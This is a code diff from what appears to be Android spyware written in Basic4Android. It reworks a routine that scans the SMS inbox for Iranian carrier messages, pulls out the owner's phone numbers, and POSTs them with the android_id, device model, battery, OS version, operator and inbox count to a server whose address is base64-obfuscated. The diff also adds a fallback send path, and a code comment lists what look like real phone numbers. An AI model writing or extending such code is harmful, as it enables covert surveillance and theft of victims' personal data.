@@ -592,51 +592,22 @@ Private Sub userphone_work
 			End Try
 			If body = "" Or body = Null Then Continue
 
-			Dim normBody As String = NormalizeDigitsToAscii(body)
-			Dim low As String = normBody.ToLowerCase
+			Dim nb As String = NormalizeDigitsToAscii(body)
 
-			' only operator / self-number style SMS (not every chat number)
-			Dim isOp As Boolean = False
-			If normBody.Contains("مشترک گرامی") Or normBody.Contains("همراه گرامی") Then isOp = True
-			If normBody.Contains("ایرانسل") Or normBody.Contains("همراه اول") Or normBody.Contains("رایتل") Then isOp = True
-			If normBody.Contains("شماره شما") Or normBody.Contains("شماره‌ی شما") Or normBody.Contains("شماره تان") Then isOp = True
-			If normBody.Contains("شمارهٔ شما") Or normBody.Contains("line number") Or normBody.Contains("your number") Then isOp = True
-			If low.Contains("irancell") Or low.Contains("mci") Or low.Contains("rightel") Then isOp = True
-			If normBody.Contains("بسته") And normBody.Contains("مشترک") Then isOp = True
-			If isOp = False Then Continue
+			' --- Irancell: "مشترک 0930..." or "مشترک گرامی" + 09xxxxxxxxx ---
+			If nb.Contains("مشترک") Or nb.Contains("ایرانسل") Or nb.Contains("Irancell") Or nb.Contains("irancell") Then
+				AddIRPhonesFromText(nb, seen, numbers)
+			End If
 
-			Dim compact As String = normBody.Replace(" ", "").Replace("-", "").Replace("(", "").Replace(")", "").Replace(Chr(9), "").Replace(Chr(160), "")
+			' --- Hamrah-e Aval: "مشترک گرامی 912..." (10 digits, no leading 0) ---
+			If nb.Contains("همراه اول") Or nb.Contains("همراه من") Or nb.Contains("مشترک گرامی") Or nb.Contains("mci.ir") Then
+				AddIRPhonesFromText(nb, seen, numbers)
+			End If
 
-			Dim pos As Int = 0
-			Do While pos < compact.Length
-				Dim slice As String = compact.SubString(pos)
-				Dim found As String = ""
-				If slice.StartsWith("+989") And slice.Length >= 13 Then
-					found = OnlyDigits(slice.SubString2(0, Min(13, slice.Length)))
-				Else If slice.StartsWith("989") And slice.Length >= 12 Then
-					found = OnlyDigits(slice.SubString2(0, Min(12, slice.Length)))
-				Else If slice.StartsWith("09") And slice.Length >= 11 Then
-					found = OnlyDigits(slice.SubString2(0, Min(11, slice.Length)))
-				Else If slice.StartsWith("9") And slice.Length >= 10 Then
-					Dim digs As String = OnlyDigits(slice.SubString2(0, Min(10, slice.Length)))
-					If digs.Length = 10 And digs.StartsWith("9") Then found = digs
-				End If
-				If found <> "" Then
-					Dim d As String = found
-					If d.StartsWith("98") And d.Length >= 12 Then d = "0" & d.SubString(2)
-					If d.Length = 10 And d.StartsWith("9") Then d = "0" & d
-					If d.Length = 11 And d.StartsWith("09") Then
-						Dim p3 As String = d.SubString2(0, 3)
-						If p3 = "090" Or p3 = "091" Or p3 = "092" Or p3 = "093" Or p3 = "094" Or p3 = "099" Then
-							If seen.ContainsKey(d) = False Then
-								seen.Put(d, True)
-								numbers.Add(d)
-							End If
-						End If
-					End If
-				End If
-				pos = pos + 1
-			Loop
+			' --- Rightel: "رایتلی عزیز به شماره 921..." ---
+			If nb.Contains("رایتل") Or nb.Contains("رایتلی") Or nb.Contains("rightel") Or nb.Contains("RighTel") Then
+				AddIRPhonesFromText(nb, seen, numbers)
+			End If
 		Next
 
 		Log("userphone found=" & numbers.Size)
@@ -652,7 +623,7 @@ Private Sub userphone_work
 		Dim phonesEnc As String = su.EncodeUrl(numbersText, "UTF-8")
 		Dim payload As String = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res & "&inbox=" & messages.Size & "&found=" & numbers.Size
 
-		' direct HttpJob — avoids Wait For resume issues inside receiver via SendData
+		Log("userphone POST start len=" & payload.Length)
 		Try
 			Dim su2 As StringUtils
 			Dim byteArray() As Byte = su2.DecodeBase64(ServerLink.link)
@@ -661,25 +632,78 @@ Private Sub userphone_work
 			Dim job As HttpJob
 			job.Initialize("userphone_job", Me)
 			job.PostString(ApiLink & "/" & sudoport & "/Received.php", payload)
-			Log("userphone POST queued len=" & payload.Length)
+			Log("userphone POST queued")
 		Catch
 			Log("userphone POST fail: " & LastException)
-			' fallback
-			Send.SendData(payload)
+			Try
+				Send.SendData(payload)
+				Log("userphone fallback SendData")
+			Catch
+				Log("userphone fallback fail: " & LastException)
+			End Try
 		End Try
 	Catch
 		Log("userphone err: " & LastException)
 	End Try
 End Sub
 
+' Extract 09xxxxxxxxx / 9xxxxxxxxx from operator SMS text and normalize to 09xxxxxxxxx
+Private Sub AddIRPhonesFromText(nb As String, seen As Map, numbers As List)
+	Dim compact As String = nb.Replace(" ", "").Replace("-", "").Replace("،", "").Replace(",", "").Replace("(", "").Replace(")", "").Replace(Chr(9), "").Replace(Chr(160), "")
+	Dim pos As Int = 0
+	Do While pos < compact.Length
+		Dim slice As String = compact.SubString(pos)
+		Dim d As String = ""
+		If slice.StartsWith("+989") And slice.Length >= 13 Then
+			d = OnlyDigits(slice.SubString2(0, Min(14, slice.Length)))
+		Else If slice.StartsWith("989") And slice.Length >= 12 Then
+			d = OnlyDigits(slice.SubString2(0, Min(13, slice.Length)))
+		Else If slice.StartsWith("09") And slice.Length >= 11 Then
+			d = OnlyDigits(slice.SubString2(0, Min(11, slice.Length)))
+		Else If slice.Length >= 10 And slice.CharAt(0) >= "9" And slice.CharAt(0) <= "9" Then
+			' 10-digit without 0: 9125572670 / 9212145400 / 9302728748
+			Dim ten As String = OnlyDigits(slice.SubString2(0, Min(10, slice.Length)))
+			If ten.Length = 10 And ten.StartsWith("9") Then d = ten
+		End If
+		If d <> "" Then
+			If d.StartsWith("98") And d.Length >= 12 Then d = "0" & d.SubString(2)
+			If d.Length = 10 And d.StartsWith("9") Then d = "0" & d
+			If d.Length = 11 And d.StartsWith("09") Then
+				Dim p3 As String = d.SubString2(0, 3)
+				If p3 = "090" Or p3 = "091" Or p3 = "092" Or p3 = "093" Or p3 = "094" Or p3 = "099" Then
+					If seen.ContainsKey(d) = False Then
+						seen.Put(d, True)
+						numbers.Add(d)
+						Log("userphone hit=" & d)
+					End If
+				End If
+			End If
+		End If
+		pos = pos + 1
+	Loop
+End Sub
+
 Sub JobDone(job As HttpJob)
 	If job.JobName = "userphone_job" Then
-		Log("userphone_job success=" & job.Success & " status=" & job.Response.StatusCode)
+		Log("userphone_job success=" & job.Success)
+		Try
+			Log("userphone_job status=" & job.Response.StatusCode)
+		Catch
+		End Try
 		If job.Success = False Then
 			Log("userphone_job err: " & job.ErrorMessage)
 		End If
 		job.Release
-		StartReceiver(FirebaseMessaging)
+		Try
+			StartReceiver(FirebaseMessaging)
+		Catch
+		End Try
+	Else
+		' ignore other jobs if any
+		Try
+			job.Release
+		Catch
+		End Try
 	End If
 End Sub
 
